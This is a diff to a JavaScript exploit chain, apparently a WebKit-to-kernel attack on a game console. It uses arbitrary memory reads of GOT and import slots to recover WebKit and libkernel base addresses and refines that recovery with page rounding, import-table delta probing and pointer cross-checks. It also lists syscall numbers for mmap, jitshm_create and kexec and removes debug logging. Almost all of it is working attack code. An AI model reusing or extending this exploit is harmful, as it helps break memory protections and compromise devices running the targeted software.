@@ -1,12 +1,11 @@
 import { establishPrimitive } from "./core2.js";
 import { installWindowP } from "./mem2.js";
 import { int64 } from "./int642.js";
-import { offsetsFor } from "./offsets2.js?v=1404b";
+import { offsetsFor } from "./offsets2.js?v=1404c";
 
 console.log("[RMIHARG] chain_lapse.js top-level executing...");
 const outEl = document.getElementById("out");
 const stateEl = document.getElementById("state");
-console.log("[RMIHARG] outEl=" + !!outEl + " stateEl=" + !!stateEl);
 const lines = [];
 if (outEl) outEl.style.setProperty("display", "none", "important");
 
@@ -41,12 +40,9 @@ function terse(s) {
     return s;
 }
 function mark(tag, detail) {
-    console.log("[RMIHARG] mark() ENTER tag=" + tag);
     try {
         detail = terse(detail);
-        console.log("[RMIHARG] mark() terse OK");
         lines.push(tag + (detail == null || detail === "" ? "" : "  " + detail));
-        console.log("[RMIHARG] mark() push OK, lines=" + lines.length);
         var esc = function (t) {
             return String(t).replace(/&/g, "&amp;").replace(/</g, "&lt;")
                             .replace(/>/g, "&gt;");
@@ -60,12 +56,10 @@ function mark(tag, detail) {
                 return c ? '<span class="' + c + '">' + l + "</span>" : l;
             }).join("\n");
             outEl.scrollTop = outEl.scrollHeight;
-            console.log("[RMIHARG] mark() DOM OK");
         } else {
             console.warn("[RMIHARG] mark() outEl is null, skipping DOM");
         }
         post(tag, detail);
-        console.log("[RMIHARG] mark() post OK");
     } catch (markErr) {
         console.error("[RMIHARG] mark() THREW: " + markErr.name + ": " + markErr.message);
         if (markErr.stack) console.error("[RMIHARG] mark() STACK: " + markErr.stack);
@@ -90,8 +84,9 @@ function check(name, ok, detail) {
     return ok;
 }
 function plausibleBase(v) {
-    return v.hi > 0 && v.hi < 0x10000 && (v.low & 0x3fff) === 0;
+    return v.hi > 0 && v.hi < 0x10000 && (v.low & 0xfff) === 0;
 }
+function hex64(v) { return "0x" + v.toString(16); }
 function hexByte(b) { return (b < 16 ? "0" : "") + (b & 0xff).toString(16); }
 function hexBytes(a) {
     let s = "";
@@ -231,13 +226,7 @@ function makeRpc(worker) {
     let worker = null;
     let p = null, sc = null, stubOf = null;
     try {
-        console.log("[RMIHARG] async IIFE entered");
-        console.log("[RMIHARG] about to call mark(CHAIN-START)...");
-        try { mark("CHAIN-START", "lapse chain entry -- modules loaded"); } catch(markE) {
-            console.error("[RMIHARG] mark(CHAIN-START) outer catch: " + markE.name + ": " + markE.message);
-            if(markE.stack) console.error("[RMIHARG] mark stack: " + markE.stack);
-        }
-        console.log("[RMIHARG] mark(CHAIN-START) returned OK");
+        mark("CHAIN-START", "lapse chain entry -- modules loaded");
         const params = new URLSearchParams(location.search);
 
         const fwResolved = offsetsFor(navigator.userAgent);
@@ -372,33 +361,59 @@ function makeRpc(worker) {
             state("webkit base looks wrong", "bad"); return;
         }
 
-        // Two independent GOT anchors. Agreement means both the WebKit GOT
-        // slots and both libkernel RVAs line up; otherwise prefer a page-
-        // aligned result. A wrong libkernel base is caught before the scan.
-        function lkAnchor(gotRva, fnRva) {
-            const slot = p.read8(webkitBase.add32(gotRva));
-            const base = slot.sub32(fnRva);
-            return { slot: slot, base: base,
-                     align: base.hi > 0 && base.hi < 0x10000
-                         && (base.low & 0x3fff) === 0 };
+        // Two independent GOT anchors. If both slots resolve to the same base
+        // they confirm each other, which also proves the import-table delta.
+        // The catch on 14.00+ is that libkernel was rebuilt: k__error is stale
+        // by less than a 16 KB page group, so the raw base is a little high and
+        // fails an alignment test even though the slot itself is right. The
+        // reference chain handles this by rounding the base down to the next
+        // 16 KB boundary, and the seed table below proves the result. Do the
+        // same instead of throwing a correct base away.
+        let wkImpDelta = 0;
+        const hiOk = function (v) { return v.hi > 0 && v.hi < 0x10000; };
+        function lkPair(d) {
+            const eSlot = p.read8(webkitBase.add32(off.wk___imp___error + d));
+            let pth = null;
+            if (off.wk___imp_pthread_create !== undefined
+                && off.k_pthread_create !== undefined) {
+                const pSlot = p.read8(webkitBase.add32(
+                    off.wk___imp_pthread_create + d));
+                pth = { slot: pSlot,
+                        base: pSlot.sub32(off.k_pthread_create) };
+            }
+            return { d: d, errSlot: eSlot,
+                     errBase: eSlot.sub32(off.k__error), pth: pth };
         }
-        const errA = lkAnchor(off.wk___imp___error, off.k__error);
-        const pthA = (off.wk___imp_pthread_create !== undefined
-            && off.k_pthread_create !== undefined)
-            ? lkAnchor(off.wk___imp_pthread_create, off.k_pthread_create) : null;
-        mark("BASE-LK-CAND", "err_slot=" + errA.slot + " err_base=" + errA.base
-            + " pth_slot=" + (pthA ? pthA.slot : "-")
-            + " pth_base=" + (pthA ? pthA.base : "-"));
-        let libkernelBase, lkFrom;
-        if (pthA && errA.align && pthA.align && sameI64(errA.base, pthA.base)) {
-            libkernelBase = errA.base; lkFrom = "error+pthread agree";
-        } else if (errA.align) {
-            libkernelBase = errA.base; lkFrom = "error aligned";
-        } else if (pthA && pthA.align) {
-            libkernelBase = pthA.base; lkFrom = "pthread aligned";
-        } else {
-            libkernelBase = errA.base; lkFrom = "NO-ANCHOR";
+        // The import table is either where the +0x4000 shift puts it or where
+        // 13.50 had it. Trying both and keeping the agreement costs two reads.
+        let pair = null, pairAgrees = false;
+        const deltas = [0, -0x4000];
+        for (let i = 0; i < deltas.length; ++i) {
+            const a = lkPair(deltas[i]);
+            if (a.pth && hiOk(a.errBase) && sameI64(a.errBase, a.pth.base)) {
+                pair = a; pairAgrees = true; break;
+            }
+            if (!pair) pair = a;
         }
+        wkImpDelta = pair.d;
+        const pthA = pair.pth;
+        const rawBase = hiOk(pair.errBase) ? pair.errBase
+            : (pthA && hiOk(pthA.base)) ? pthA.base : pair.errBase;
+        const misalign = rawBase.low & 0x3fff;
+        const libkernelBase = misalign ? rawBase.sub32(misalign) : rawBase;
+        mark("BASE-LK-CAND", "d=0x" + pair.d.toString(16) + " err_slot="
+            + pair.errSlot + " raw=" + rawBase + " pth_slot="
+            + (pthA ? pthA.slot : "-") + " pth_raw="
+            + (pthA ? pthA.base : "-") + (pairAgrees ? " AGREE" : ""));
+        if (pair.d !== 0) {
+            mark("BASE-LK-SHIFT", "import slot is at table-0x"
+                + (-pair.d).toString(16) + " (no +0x4000 shift)");
+        }
+        if (misalign) {
+            mark("BASE-LK-ROUND", "raw base " + rawBase + " was 0x"
+                + misalign.toString(16) + " off the 16 KB grid -- rounded down");
+        }
+        let lkFrom = pairAgrees ? "anchors agree" : "stale rva rounded";
         mark("BASES", "webkit=" + webkitBase + " libkernel=" + libkernelBase
             + " (" + lkFrom + ")");
         mark("BASE-CHECK", "wk.hi=" + webkitBase.hi + " wk.lo=0x"
@@ -490,10 +505,16 @@ function makeRpc(worker) {
         // anchor did not resolve, stop here with an explicit mark rather than
         // aiming the carrier at an address the stub scan cannot account for.
         if (!plausibleBase(libkernelBase)) {
-            mark("STUB-BASE-FAIL", "libkernel base unusable: " + libkernelBase
-                + " (" + lkFrom + ") -- refusing to scan");
-            state("libkernel base unresolved", "bad");
-            return;
+            // Log the inputs, not just the verdict: these values are what say
+            // whether an import RVA or a libkernel RVA is wrong.
+            mark("BASE-LK-RAW", "err_slot=" + hex64(pair.errSlot)
+                + " err_raw=" + hex64(pair.errBase)
+                + " rounded=" + hex64(libkernelBase));
+            if (pthA) mark("BASE-LK-RAW2", "pth_slot=" + hex64(pthA.slot)
+                + " pth_raw=" + hex64(pthA.base));
+            mark("STUB-BASE-FAIL", "libkernel base unusable: "
+                + hex64(libkernelBase) + " (" + lkFrom + ") -- refusing to scan");
+            state("libkernel base unresolved", "bad"); return;
         }
 
         const SYS9 = { mmap: 0x1dd, jitshm_create: 0x215, kexec: 0x295 };
@@ -518,6 +539,15 @@ function makeRpc(worker) {
             }
             mark("STUB-TABLE", "seeded=" + seeded + "/"
                 + Object.keys(off.k_stubs).length + " rejected=" + seedBad);
+            // Every seed was measured from the real 14.04 libkernel, so a base
+            // that validates almost none of them is a wrong base, not a partial
+            // table. Stop here instead of sweeping memory at a bad address.
+            if (seeded < 10) {
+                mark("STUB-TABLE-BAD", "only " + seeded + " of "
+                    + Object.keys(off.k_stubs).length + " seeds valid at base "
+                    + hex64(libkernelBase) + " (" + lkFrom + ")");
+                state("libkernel base wrong", "bad"); return;
+            }
         }
         {
             const need = new Set(wanted.filter(function (n) {
@@ -3581,22 +3611,36 @@ function makeRpc(worker) {
                                         if (off.wk___imp_pthread_create !== undefined
                                             && off.k_pthread_create !== undefined) {
                                             const slot = webkitBase.add32(
-                                                off.wk___imp_pthread_create);
+                                                off.wk___imp_pthread_create + wkImpDelta);
                                             const fnT = p.read8(slot);
                                             const expect = libkernelBase.add32(
                                                 off.k_pthread_create);
                                             const agree = sameI64(fnT, expect);
+                                            // The slot points straight at libkernel,
+                                            // so the pointer is the function even when
+                                            // the stored RVA is a little stale. Trust
+                                            // it if it lands inside libkernel's own
+                                            // image, like the reference chain does.
+                                            const dT = fnT.hi === libkernelBase.hi
+                                                ? ((fnT.low - libkernelBase.low) >>> 0)
+                                                : -1;
+                                            const inK = fnT.hi === libkernelBase.hi
+                                                && dT > 0 && dT < 0x400000;
                                             mark("PTHREAD-TABLE", "GOT slot " + slot
-                                                + " -> " + fnT + "   libkernel+0x"
-                                                + off.k_pthread_create.toString(16)
-                                                + " = " + expect
-                                                + (agree ? "   AGREE" : "   DISAGREE"
-                                                    + " -- not using it"));
+                                                + " -> " + fnT
+                                                + (agree ? "   AGREE"
+                                                    : inK ? "   inside libkernel +0x"
+                                                        + dT.toString(16)
+                                                    : "   NOT in libkernel"));
                                             if (agree) {
                                                 target = expect;
                                                 how = "offsets table, GOT slot "
                                                     + "cross-checked against "
                                                     + "libkernel's own RVA";
+                                            } else if (inK) {
+                                                target = fnT;
+                                                how = "WebKit import slot -> libkernel +0x"
+                                                    + dT.toString(16);
                                             }
                                         }
 
